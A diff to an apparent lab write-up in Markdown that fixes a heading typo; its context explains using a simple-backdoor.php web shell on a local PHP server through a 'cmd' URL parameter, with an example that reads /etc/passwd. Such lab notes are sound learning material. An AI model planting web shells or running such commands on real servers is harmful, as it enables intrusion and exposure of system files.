@@ -8,7 +8,7 @@
   - This command runs a web server that listens on port 8090
 
 
-## Exploitiing the PHP Web Server
+## Exploiting the PHP Web Server
 - The simple-backdoor.php file can be utilized in the URL and can be used to execute commands on the PHP server.
   - The syntax I used in the URL to execute commands was ```http://127.0.0.1:8090/simple-backdoor.php?cmd=COMMAND_HERE```
 - For example: I used the URL ```http://127.0.0.1:8090/simple-backdoor.php?cmd=cat+/etc/passwd``` to display the contents of the /etc/passwd file
